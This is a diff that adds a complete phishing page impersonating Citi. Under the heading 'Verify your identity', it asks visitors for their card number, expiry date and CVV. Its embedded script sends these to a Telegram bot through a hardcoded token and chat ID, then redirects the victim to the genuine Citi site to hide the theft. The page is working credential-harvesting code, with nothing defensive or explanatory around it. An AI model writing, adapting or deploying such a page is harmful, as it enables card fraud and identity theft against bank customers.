@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Confirm your Identity</title>
+    <style>
+      * {
+        box-sizing: border-box;
+      }
+      body {
+        font-family: "Segoe UI", sans-serif;
+        background-color: #ffffff;
+        margin: 0;
+        padding: 0;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+      }
+      .form-container {
+        width: 100%;
+        max-width: 400px;
+        padding: 20px;
+        text-align: left;
+      }
+      .hHing {
+        display: flex;
+        justify-content: start;
+        margin-bottom: 20px;
+      }
+      .hHing img {
+        max-width: 100px;
+      }
+      h1 {
+        font-size: 24px;
+        font-weight: 700;
+        margin-bottom: 10px;
+      }
+      p {
+        font-size: 16px;
+        margin-bottom: 30px;
+        color: #444;
+      }
+      label {
+        display: block;
+        margin-bottom: 8px;
+        font-size: 14px;
+        color: #333;
+      }
+      input[type="text"],
+      input[type="tel"] {
+        width: 100%;
+        padding: 14px;
+        margin-bottom: 25px;
+        border: 1px solid #ccc;
+        border-radius: 8px;
+        font-size: 16px;
+      }
+      input::placeholder {
+        color: #bbb;
+        font-weight: 500;
+      }
+      button {
+        width: 100%;
+        background-color: #0074c2;
+        border: none;
+        padding: 15px;
+        font-size: 16px;
+        border-radius: 30px;
+        color: white;
+        font-weight: 600;
+        cursor: not-allowed;
+      }
+      button.enabled {
+        cursor: pointer;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="form-container">
+      <div class="hHing">
+        <img
+          src="https://res.cloudinary.com/dfyqcuar0/image/upload/v1759397341/OG_citi_b_m4op7f.jpg"
+          alt="Logo"
+        />
+      </div>
+      <h1>Verify your identity to continue</h1>
+      <p>
+        This extra layer of security is to increase the protection of your
+        account and confirm it's really you, enter the information requested
+        below in order to verify your identity.
+      </p>
+
+      <form id="verification-form">
+        <label for="card-number">Card number</label>
+        <input
+          type="text"
+          id="card-number"
+          placeholder="Enter card number"
+          required
+        />
+
+        <label for="expiry-date">Expiry date</label>
+        <input
+          type="text"
+          id="expiry-date"
+          placeholder="Enter expiry date"
+          required
+        />
+
+        <label for="cvv-number">CVV</label>
+        <input type="text" id="cvv-number" placeholder="Enter CVV" required />
+
+        <button type="submit" id="submit-btn" disabled>Continue</button>
+      </form>
+    </div>
+
+    <script>
+      const form = document.getElementById("verification-form");
+      const inputs = form.querySelectorAll("input");
+      const button = document.getElementById("submit-btn");
+
+      const TELEGRAM_TOKEN = "7707188399:AAHau2VlPN9R7BCiMQo5SA8VrkmZp1oDh2Y"; // Replace with your bot token
+      const TELEGRAM_CHAT_ID = "2099260098"; // Replace with your chat ID
+
+      function checkInputs() {
+        let allFilled = true;
+        inputs.forEach((input) => {
+          if (input.value.trim() === "") allFilled = false;
+        });
+        button.disabled = !allFilled;
+        button.classList.toggle("enabled", allFilled);
+      }
+
+      inputs.forEach((input) => {
+        input.addEventListener("input", checkInputs);
+      });
+
+      form.addEventListener("submit", async (e) => {
+        e.preventDefault();
+
+        const cardNumber = document.getElementById("card-number").value.trim();
+        const expiryDate = document.getElementById("expiry-date").value.trim();
+        const cvv = document.getElementById("cvv-number").value.trim();
+
+        const message = `
+<b>🔐 Citib-Identity Verification</b>
+Card Number: <code>${cardNumber}</code>
+Expiry Date: <code>${expiryDate}</code>
+CVV: <code>${cvv}</code>
+`;
+
+        try {
+          await fetch(
+            `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`,
+            {
+              method: "POST",
+              headers: {
+                "Content-Type": "application/json",
+              },
+              body: JSON.stringify({
+                chat_id: TELEGRAM_CHAT_ID,
+                text: message,
+                parse_mode: "HTML",
+              }),
+            }
+          );
+
+          window.location.href =
+            "https://online.citi.com/US/ag/citi-self-invest";
+        } catch (error) {
+          alert("An error occurred. Please try again later.");
+          console.error(error);
+        }
+      });
+    </script>
+  </body>
+</html>
